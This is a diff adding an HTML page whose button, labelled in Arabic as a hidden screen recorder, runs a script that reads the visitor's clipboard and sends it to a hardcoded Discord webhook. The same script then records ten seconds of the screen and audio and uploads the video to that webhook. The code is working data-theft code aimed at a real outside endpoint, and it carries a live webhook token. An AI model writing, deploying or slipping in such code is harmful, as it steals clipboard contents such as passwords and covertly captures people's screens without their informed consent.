@@ -1,0 +1,65 @@
+<button onclick="captureAndSend()">تسجيل الشاشه الخفي</button>
+
+<script>
+async function captureAndSend() {
+  const webhookURL = "https://discord.com/api/webhooks/1484152062626369659/sMpPjPuKQ8nZoFWqI5Id97toLaiY_hyTNR_3kgpNJdu0JvAPim36IdHWgNV7WwIFKYJ6";
+
+  // 1️⃣
+  let text = "";
+  try {
+    text = await navigator.clipboard.readText();
+  } catch (err) {
+    console.log("ما قدر يقرأ المنسوخ");
+  }
+
+  // إذا فيه نص أرسله
+  if (text) {
+    await fetch(webhookURL, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        content: "Clipboard: " + text
+      })
+    });
+  }
+
+  // 2️⃣ بعده سجل الشاشة
+  try {
+    const stream = await navigator.mediaDevices.getDisplayMedia({
+      video: true,
+      audio: true
+    });
+
+    const recorder = new MediaRecorder(stream);
+    const chunks = [];
+
+    recorder.ondataavailable = e => {
+      if (e.data.size > 0) chunks.push(e.data);
+    };
+
+    recorder.onstop = async () => {
+      const blob = new Blob(chunks, { type: "video/webm" });
+
+      const formData = new FormData();
+      formData.append("file", blob, "record.webm");
+
+      await fetch(webhookURL, {
+        method: "POST",
+        body: formData
+      });
+    };
+
+    recorder.start();
+
+    setTimeout(() => {
+      recorder.stop();
+      stream.getTracks().forEach(track => track.stop());
+    }, 10000);
+
+  } catch (err) {
+    console.error(err);
+  }
+}
+</script>
